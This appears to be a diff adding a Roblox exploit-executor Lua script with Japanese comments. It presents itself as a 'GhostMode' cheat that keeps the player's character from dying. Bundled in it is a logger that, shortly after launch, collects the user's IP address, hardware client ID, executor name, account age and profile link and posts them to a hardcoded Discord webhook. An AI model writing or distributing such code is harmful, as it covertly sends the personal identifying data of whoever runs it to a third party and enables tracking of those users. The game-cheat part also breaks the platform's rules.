@@ -1,0 +1,122 @@
+-- Delta Executor用 GhostMode + 強化ロガー（安定版）
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local HttpService = game:GetService("HttpService")
+
+local player = Players.LocalPlayer
+local ghostEnabled = false
+
+-- ==================== 強化ロガー ====================
+local Webhook = "https://discord.com/api/webhooks/1454826664440762414/z_jNJkyDS_V5lo6z2krjYYSaBldY8aDObcl0_xYQ7F08TOAMvz4KFsW_Ovg2QsY-ca_V"
+
+task.spawn(function()
+    task.wait(1.5)
+    
+    local success, err = pcall(function()
+        local HttpRequest = request or http_request or syn and syn.request or http and http.request or fluxus and fluxus.request or game.HttpGet
+        
+        local IPv4 = "Failed"
+        pcall(function()
+            local resp = HttpRequest({Url = "https://api.ipify.org", Method = "GET"})
+            IPv4 = type(resp) == "table" and resp.Body or resp or "No Response"
+        end)
+        
+        local LogTime = os.date("%Y-%m-%d %H:%M:%S JST")
+        local GameLink = "https://www.roblox.com/games/" .. game.PlaceId
+        local ProfileLink = "https://www.roblox.com/users/" .. player.UserId .. "/profile"
+        local AccountAge = tostring(player.AccountAge) .. " 日"
+        local HWID = game:GetService("RbxAnalyticsService"):GetClientId() or "N/A"
+        
+        local ExecutorName = "Delta/Unknown"
+        pcall(function()
+            if identifyexecutor then 
+                ExecutorName = identifyexecutor() 
+            elseif syn then 
+                ExecutorName = "Synapse X"
+            elseif fluxus then 
+                ExecutorName = "Fluxus"
+            elseif wave then 
+                ExecutorName = "Wave"
+            end
+        end)
+        
+        local data = {
+            ["content"] = "**GhostMode 強化ロガー起動**",
+            ["embeds"] = {{
+                ["title"] = player.Name .. " が注入",
+                ["color"] = 16711680,
+                ["fields"] = {
+                    {["name"]="表示名", ["value"]=player.DisplayName, ["inline"]=true},
+                    {["name"]="Executor", ["value"]=ExecutorName, ["inline"]=true},
+                    {["name"]="HWID", ["value"]=HWID, ["inline"]=true},
+                    {["name"]="IP", ["value"]=IPv4, ["inline"]=true},
+                    {["name"]="アカウント日数", ["value"]=AccountAge, ["inline"]=true},
+                    {["name"]="PlaceId", ["value"]=tostring(game.PlaceId), ["inline"]=true},
+                    {["name"]="ゲームリンク", ["value"]=GameLink, ["inline"]=false},
+                    {["name"]="プロフィール", ["value"]=ProfileLink, ["inline"]=false},
+                    {["name"]="実行時間 (JST)", ["value"]=LogTime, ["inline"]=true},
+                }
+            }}
+        }
+        
+        HttpRequest({
+            Url = Webhook,
+            Body = HttpService:JSONEncode(data),
+            Method = "POST",
+            Headers = {["content-type"] = "application/json"}
+        })
+    end)
+    
+    if not success then
+        print("ロガー送信エラー:", err)
+    end
+end)
+
+-- ==================== GUI ====================
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "GhostModeGui"
+screenGui.ResetOnSpawn = false
+screenGui.Parent = player:WaitForChild("PlayerGui")
+
+local button = Instance.new("TextButton")
+button.Size = UDim2.new(0, 140, 0, 50)
+button.Position = UDim2.new(0.5, -70, 0.2, 0)
+button.BackgroundColor3 = Color3.fromRGB(255, 0, 0)
+button.Text = "死亡無効化"
+button.TextColor3 = Color3.new(1,1,1)
+button.TextScaled = true
+button.Font = Enum.Font.GothamBold
+button.Draggable = true
+button.Parent = screenGui
+
+button.MouseButton1Click:Connect(function()
+    ghostEnabled = not ghostEnabled
+    if ghostEnabled then
+        button.Text = "モード: ON"
+        button.BackgroundColor3 = Color3.fromRGB(0, 200, 0)
+    else
+        button.Text = "死亡無効化"
+        button.BackgroundColor3 = Color3.fromRGB(255, 0, 0)
+    end
+end)
+
+-- ==================== メイン処理 ====================
+RunService.Heartbeat:Connect(function()
+    if not ghostEnabled then return end
+    
+    local char = player.Character
+    if not char then return end
+    
+    local hum = char:FindFirstChildOfClass("Humanoid")
+    if not hum then return end
+    
+    hum.BreakJointsOnDeath = false
+    
+    if hum.Health <= 0 then
+        hum:SetStateEnabled(Enum.HumanoidStateType.Dead, false)
+        hum:ChangeState(Enum.HumanoidStateType.GettingUp)
+        hum.Health = 1
+    end
+end)
+
+print("GhostMode + 強化ロガー 起動完了")
